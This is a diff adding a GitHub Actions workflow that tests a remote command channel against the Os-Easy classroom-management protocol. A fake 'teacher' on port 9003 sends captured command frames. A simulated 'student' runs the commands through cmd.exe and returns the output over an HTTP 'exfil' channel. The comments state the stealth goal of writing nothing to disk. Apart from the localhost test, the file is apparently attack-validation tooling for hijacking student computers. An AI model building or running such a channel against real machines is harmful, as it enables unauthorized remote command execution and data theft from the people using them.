@@ -1,0 +1,154 @@
+name: zero_file_9003
+
+# Plan A validation: drop-free remote command channel over Os-Easy 9003 (cmd 0x0D).
+# A fake teacher serves the captured handshake and cmd 0x0D frames; a simulated student
+# executes the Para exactly like systemoper!SYS_RunCommand (cmd.exe /d /c) and returns
+# command output over HTTP (curl.exe).  Nothing is written to disk on the student side.
+
+on:
+  workflow_dispatch:
+    inputs:
+      commands:
+        description: 'semicolon separated commands to run'
+        required: false
+        default: 'whoami;hostname;ver'
+      exfil:
+        description: 'output channel: http or none'
+        required: false
+        default: 'http'
+      wait_seconds:
+        description: 'seconds the teacher waits for a student connection'
+        required: false
+        default: '120'
+
+jobs:
+  zero-file:
+    runs-on: windows-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.8'
+
+      - name: Selftest codec
+        shell: pwsh
+        run: |
+          python -u tools/zero_file_cmd_9003.py --selftest
+          python -u tools/fake_teacher_9003.py --selftest
+          exit 0
+
+      - name: Run zero-file channel (teacher + simulated student)
+        shell: pwsh
+        env:
+          PYTHONUNBUFFERED: '1'
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $out = Join-Path $PWD 'zero_file_out'
+          New-Item -ItemType Directory -Force -Path $out | Out-Null
+
+          $cmds = "${{ github.event.inputs.commands }}"
+          $exfil = "${{ github.event.inputs.exfil }}"
+          $wait = "${{ github.event.inputs.wait_seconds }}"
+          $argv = @(
+            '-u', 'tools/zero_file_cmd_9003.py',
+            '--listen', '0.0.0.0:9003',
+            '--target-os', 'windows',
+            '--exfil', $exfil,
+            '--http-bind', '0.0.0.0:8080',
+            '--http-url-host', '127.0.0.1',
+            '--policy', 'clear',
+            '--linger', '20',
+            '--wait', $wait,
+            '--out', $out
+          )
+          foreach ($c in $cmds.Split(';')) {
+            if ($c.Trim().Length -gt 0) { $argv += @('--cmd', $c.Trim()) }
+          }
+
+          $tlog = Join-Path $out 'teacher.log'
+          $terr = Join-Path $out 'teacher.err'
+          Write-Host "starting fake teacher on :9003 (exfil=$exfil)"
+          $tp = Start-Process python -ArgumentList $argv -PassThru `
+                  -RedirectStandardOutput $tlog -RedirectStandardError $terr
+          Write-Host "teacher pid=$($tp.Id)"
+
+          # wait until the 9003 listener is up
+          $up = $false
+          for ($i = 0; $i -lt 30; $i++) {
+            Start-Sleep -Seconds 1
+            $c = Get-NetTCPConnection -LocalPort 9003 -State Listen -ErrorAction SilentlyContinue
+            if ($c) { $up = $true; break }
+          }
+          "listening=$up" | Out-File -Encoding utf8 (Join-Path $out 'listener.txt')
+          Write-Host "listening=$up pid_of_teacher=$($tp.Id)"
+
+          # simulated student: performs the captured connect handshake, then executes 0x0D
+          $sjson = Join-Path $out 'student.json'
+          $slog = Join-Path $out 'student.log'
+          python -u tools/fake_student_9003.py --server 127.0.0.1:9003 `
+            --expect 24,45,500,13 --exec-0d --stay --timeout 25 `
+            --output $sjson *>&1 | Tee-Object -FilePath $slog
+          $sexit = $LASTEXITCODE
+          "EXITCODE=$sexit" | Out-File -Encoding utf8 (Join-Path $out 'student_exit.txt')
+          Write-Host "student_exit=$sexit"
+
+          # let the exfil POSTs and the teacher linger finish
+          $tp | Wait-Process -Timeout 60 -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 2
+          if (-not $tp.HasExited) { Stop-Process -Id $tp.Id -Force -ErrorAction SilentlyContinue }
+          Write-Host '--- teacher.log (tail) ---'
+          if (Test-Path $tlog) { Get-Content $tlog -Tail 40 }
+
+          # snapshot: kill3.bat must NOT exist (zero-file plan), no batch was written
+          $bat = Join-Path $PWD 'kill3.bat'
+          "kill3_bat_exists=$([bool](Test-Path $bat))" | Out-File -Encoding utf8 (Join-Path $out 'no_batch.txt')
+          Get-NetTCPConnection -LocalPort 9003 -ErrorAction SilentlyContinue |
+            Select-Object LocalAddress,LocalPort,State,OwningProcess |
+            Out-File -Encoding utf8 (Join-Path $out 'tcp9003_after.txt')
+          exit 0
+
+      - name: Summarize
+        if: always()
+        shell: pwsh
+        run: |
+          $out = Join-Path $PWD 'zero_file_out'
+          $md = Join-Path $out 'summary.md'
+          $lines = @('# zero_file_9003 summary', '')
+          $files = @('listener.txt','student_exit.txt','no_batch.txt','student.json','recv.jsonl','teacher.json')
+          foreach ($f in $files) {
+            $p = Join-Path $out $f
+            $lines += "## $f"
+            if (Test-Path $p) {
+              $lines += '```'
+              $lines += (Get-Content $p -Raw)
+              $lines += '```'
+            } else { $lines += '_missing_' }
+            $lines += ''
+          }
+          $lines += '## teacher.log'
+          $tp = Join-Path $out 'teacher.log'
+          if (Test-Path $tp) {
+            $lines += '```'
+            $lines += (Get-Content $tp -Raw)
+            $lines += '```'
+          }
+          $lines += ''
+          $lines += '## teacher.err'
+          $te = Join-Path $out 'teacher.err'
+          if (Test-Path $te) {
+            $lines += '```'
+            $lines += (Get-Content $te -Raw)
+            $lines += '```'
+          }
+          $lines -join "`n" | Out-File -Encoding utf8 $md
+          $md | Out-File -Append -Encoding utf8 $env:GITHUB_STEP_SUMMARY
+
+      - name: Upload artifact
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: zero_file_9003_output
+          path: zero_file_out
+          if-no-files-found: warn
